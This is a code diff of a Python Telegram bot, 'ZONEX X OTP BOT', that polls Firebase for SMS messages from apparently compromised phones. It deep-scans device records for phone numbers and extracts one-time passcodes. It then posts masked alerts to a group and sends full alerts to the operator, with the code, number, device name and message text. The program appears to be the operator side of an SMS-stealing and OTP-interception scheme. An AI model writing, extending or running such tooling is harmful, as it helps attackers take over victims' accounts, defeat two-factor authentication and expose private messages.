@@ -1,8 +1,9 @@
+
 #!/usr/bin/env python3
 """
 ╔══════════════════════════════════════════╗
-║        ZONEX X OTP BOT v6.2              ║
-║  Deep Phone Extraction + Exact Era Style ║
+║        ZONEX X OTP BOT v7.0              ║
+║  Exact Era X Style Layout + Deep Fixes   ║
 ╚══════════════════════════════════════════╝
 """
 
@@ -295,8 +296,23 @@ def kb_channels(missing: list[str]) -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup(rows)
 
 # ══════════════════════════════════════════════════════════════════════════════
-#  ★★★ DEEP PHONE EXTRACTION (FIXED) ★★★
+#  ★★★ COUNTRY, PHONE MASKING & DETECTION (NEW) ★★★
 # ══════════════════════════════════════════════════════════════════════════════
+
+def get_country_str(phone: str) -> str:
+    if not phone or phone == "—": return "Unknown 🌐"
+    clean = re.sub(r'\D', '', phone)
+    if phone.startswith("+91") or (len(clean) == 10 and clean[0] in '6789'):
+        return "India 🇮🇳"
+    elif phone.startswith("+92"):
+        return "Pakistan 🇵🇰"
+    elif phone.startswith("+880"):
+        return "Bangladesh 🇧🇩"
+    elif phone.startswith("+977"):
+        return "Nepal 🇳🇵"
+    elif phone.startswith("+94"):
+        return "Sri Lanka 🇱🇰"
+    return "Unknown 🌐"
 
 def mask_phone(phone: str) -> str:
     if not phone or phone == "—": return "—"
@@ -326,7 +342,7 @@ def _normalize_phone(ph) -> str:
 def _extract_phone(info: dict) -> str:
     if not isinstance(info, dict): return "—"
     
-    # 1. Check standard keys first
+    # Standard keys
     keys = ("mobNo", "phoneNumber", "phone", "mobile", "Mobile", "phone_number", "PhoneNumber", "contact", "number", "msisdn")
     for k in keys:
         v = info.get(k)
@@ -334,18 +350,15 @@ def _extract_phone(info: dict) -> str:
             n = _normalize_phone(v)
             if n != "—": return n
             
-    # 2. DEEP SCAN: Check EVERY string value in the dictionary
+    # Deep Scan
     for k, v in info.items():
         if isinstance(v, str):
-            # Remove spaces, brackets, dashes for clean regex
             clean_str = re.sub(r'[\s\-\(\)]', '', v)
-            # Look for +91XXXXXXXXXX or 10 digit number starting with 6-9
             match = re.search(r'(?:\+91|0)?[6-9]\d{9}\b', clean_str)
             if match:
                 n = _normalize_phone(match.group(0))
                 if n != "—": return n
                 
-    # 3. Check SIMs array if present
     sims = info.get("sims") or {}
     sim_list = sims if isinstance(sims, list) else list(sims.values())
     for sim in sim_list:
@@ -360,8 +373,7 @@ def _extract_phone(info: dict) -> str:
 
 def _has_valid_phone(info: dict) -> bool:
     if not isinstance(info, dict): return False
-    phone = _extract_phone(info)
-    return phone != "—"
+    return _extract_phone(info) != "—"
 
 def _is_online_fb(info: dict) -> bool:
     if not isinstance(info, dict): return False
@@ -397,7 +409,7 @@ def _build_device_record(info: dict, dev_id: str) -> dict:
     }
 
 # ══════════════════════════════════════════════════════════════════════════════
-#  ★★★ FIREBASE FETCH & GROUP MONITORING (EXACT ERA STYLE) ★★★
+#  ★★★ EXACT ERA X STYLE ALERT & FETCH ★★★
 # ══════════════════════════════════════════════════════════════════════════════
 
 async def fb_get(url: str, path: str, key: str = "") -> Optional[dict]:
@@ -413,31 +425,37 @@ async def fb_get(url: str, path: str, key: str = "") -> Optional[dict]:
 
 async def send_group_alert(bot, info: dict, msg_data: dict):
     if not data.get("group_alerts_enabled", True): return
-    phone = mask_phone(info.get('phone', '—'))
-    country = "India 🇮🇳" if phone.startswith("+91") else "Unknown 🌐"
     
-    # Show full message safely
-    raw_msg = msg_data.get('msg', '')
-    safe_msg = html.escape(raw_msg) if raw_msg else "No content"
+    phone = info.get('phone', '—')
+    country_str = get_country_str(phone)
+    masked_phone = mask_phone(phone)
+    device_name = info.get('name', 'Unknown Device')
     
+    # EXACT GROUP LAYOUT
     alert_text = (
-        "⚡ <b>𝐙𝐎𝐍𝐄𝐗 𝐗 | 𝐎𝐓𝐏 𝐀𝐋𝐄𝐑𝐓</b> ⚡\n\n"
-        "━━━━━━━━━━━━━━━━━━━━\n\n"
-        "🔐 <b>𝐕𝐄𝐑𝐈𝐅𝐈𝐂𝐀𝐓𝐈𝐎𝐍 𝐒𝐓𝐀𝐓𝐔𝐒</b>\n"
-        "New SMS Received (Code Hidden)\n\n"
-        "━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"🌍 <b>𝐂𝐎𝐔𝐍𝐓𝐑𝐘</b>\n{country}\n\n"
-        f"📱 <b>𝐏𝐇𝐎𝐍𝐄 𝐍𝐔𝐌𝐁𝐄𝐑</b>\n<code>{phone}</code>\n\n"
-        f"👤 <b>𝐒𝐄𝐍𝐃𝐄𝐑</b>\n{msg_data.get('sender', 'Unknown')}\n\n"
+        "⚡ <b>𝐎𝐓𝐏 𝐆𝐑𝐎𝐔𝐏 𝐀𝐋𝐄𝐑𝐓</b> ⚡\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "—\n\n"
+        "🔐 <b>𝐕𝐄𝐑𝐈𝐅𝐈𝐂𝐀𝐓𝐈𝐎𝐍 𝐂𝐎𝐃𝐄</b>\n\n"
+        "\"<b>[Code Hidden]</b>\"\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "—\n\n"
+        f"🌍 <b>𝐂𝐎𝐔𝐍𝐓𝐑𝐘</b>\n{country_str}\n\n"
+        f"📱 <b>𝐏𝐇𝐎𝐍𝐄 𝐍𝐔𝐌𝐁𝐄𝐑</b>\n<code>{masked_phone}</code>\n\n"
+        f"👤 <b>𝐍𝐀𝐌𝐄</b>\n{device_name}\n\n"
         f"🕒 <b>𝐓𝐈𝐌𝐄</b>\n{msg_data.get('time', '—')}\n\n"
-        f"💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n<i>{safe_msg}</i>\n\n"
-        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "—\n\n"
+        "💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n"
+        "<i>Private message hidden for security.</i>\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "—\n\n"
         f"🤖 {BOT_DEV}\n"
-        "⚡ <b>𝐏𝐎𝐖𝐄𝐑𝐄𝐃 𝐁𝐘 𝐙𝐎𝐍𝐄𝐗 𝐗 𝐎𝐓𝐏</b>"
+        "⚡ <b>𝐏𝐎𝐖𝐄𝐑𝐄𝐃 𝐁𝐘 𝐙𝐎𝐍𝐄𝐗 𝐗</b>"
     )
     try:
         await bot.send_message(chat_id=TARGET_GROUP_ID, text=alert_text, parse_mode="HTML", disable_web_page_preview=True)
-        logger.info(f"🚀 Group Alert Sent: {phone}")
+        logger.info(f"🚀 Group Alert Sent: {masked_phone}")
     except Exception as e:
         logger.error(f"❌ Group Alert Failed: {e}")
 
@@ -452,12 +470,8 @@ async def fetch_otps(url: str, key: str, dev_id: str):
     for msg in reversed(list(raw.values())[-50:]):
         if not isinstance(msg, dict): continue
         
-        # Check many keys for message body
         body   = str(msg.get("message") or msg.get("body") or msg.get("text") or msg.get("msg") or msg.get("content") or "")
-        
-        # Check many keys for sender
         sender = str(msg.get("sender") or msg.get("from") or msg.get("address") or msg.get("originatingAddress") or msg.get("originator") or "Unknown")
-        
         ts     = msg.get("dateTime") or msg.get("date") or msg.get("timestamp") or msg.get("time") or ""
         msg_dt = _parse_ts_dt(ts)
         
@@ -495,14 +509,12 @@ async def refresh_firebase(cfg: dict, bot):
         record = _build_device_record(info, dev_id)
         devs[dev_id] = record
         
-        # OTP Spam Fix: Only show OTPs from last 15 mins
         valid_otps = []
         for m in raw_otps:
             if m["_dt"] and (now_dt() - m["_dt"]).total_seconds() < 900:
                 valid_otps.append(m)
         otps_map[dev_id] = valid_otps[:10]
 
-        # Group Alert Logic (Only NEW msgs from last 5 mins)
         for msg in all_msgs:
             is_recent = msg["_dt"] and (now_dt() - msg["_dt"]).total_seconds() < 300
             if is_recent:
@@ -649,12 +661,31 @@ def txt_device_card(label: str, dev_id: str) -> str:
 
 def txt_otp_alert(label: str, dev_id: str, e: dict, info: dict) -> str:
     msg_text = e.get('msg', '')
-    if len(msg_text) > 200: msg_text = msg_text[:200] + "..."
+    if len(msg_text) > 300: msg_text = msg_text[:300] + "..."
+    
+    phone = info.get('phone', '—')
+    country_str = get_country_str(phone)
+    
+    # EXACT PRIVATE LAYOUT (FULL DETAILS)
     return (
-        f"╭━━━━━━━━━━━━━━━━━━━━━━╮\n⚡ <b>𝐎𝐓𝐏 𝐀𝐋𝐄𝐑𝐓</b> ⚡\n╰━━━━━━━━━━━━━━━━━━━━━━╯\n\n"
-        f"🔐 <b>𝐕𝐄𝐑𝐈𝐅𝐈𝐂𝐀𝐓𝐈𝐎𝐍 𝐂𝐎𝐃𝐄</b>\n\n⚡ <b><code>{e['otp']}</code></b> ⚡\n\n"
-        f"╭──────────────────────╮\n📞 𝐍𝐮𝐦𝐛𝐞𝐫 › <code>{info.get('phone','—')}</code>\n📤 𝐒𝐞𝐧𝐝𝐞𝐫 › {e['sender']}\n🕐 𝐓𝐢𝐦𝐞   › {e['time']}\n╰──────────────────────╯\n\n"
-        f"💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n<i>{msg_text}</i>\n\n🤖 <b>ZONEX X OTP Bot</b> · {BOT_DEV}"
+        "⚡ <b>𝐎𝐓𝐏 𝐀𝐋𝐄𝐑𝐓</b> ⚡\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "—\n\n"
+        "🔐 <b>𝐕𝐄𝐑𝐈𝐅𝐈𝐂𝐀𝐓𝐈𝐎𝐍 𝐂𝐎𝐃𝐄</b>\n\n"
+        f"\"<b><code>{e['otp']}</code></b>\"\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "—\n\n"
+        f"🌍 <b>𝐂𝐎𝐔𝐍𝐓𝐑𝐘</b>\n{country_str}\n\n"
+        f"📱 <b>𝐏𝐇𝐎𝐍𝐄 𝐍𝐔𝐌𝐁𝐄𝐑</b>\n<code>{phone}</code>\n\n"
+        f"👤 <b>𝐍𝐀𝐌𝐄</b>\n{info.get('name', '—')}\n\n"
+        f"🕒 <b>𝐓𝐈𝐌𝐄</b>\n{e['time']}\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "—\n\n"
+        f"💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n<i>{html.escape(msg_text)}</i>\n\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        "—\n\n"
+        f"🤖 {BOT_DEV}\n"
+        "⚡ <b>𝐏𝐎𝐖𝐄𝐑𝐄𝐃 𝐁𝐘 𝐙𝐎𝐍𝐄𝐗 𝐗</b>"
     )
 
 def txt_user_panel(uid: int) -> str:
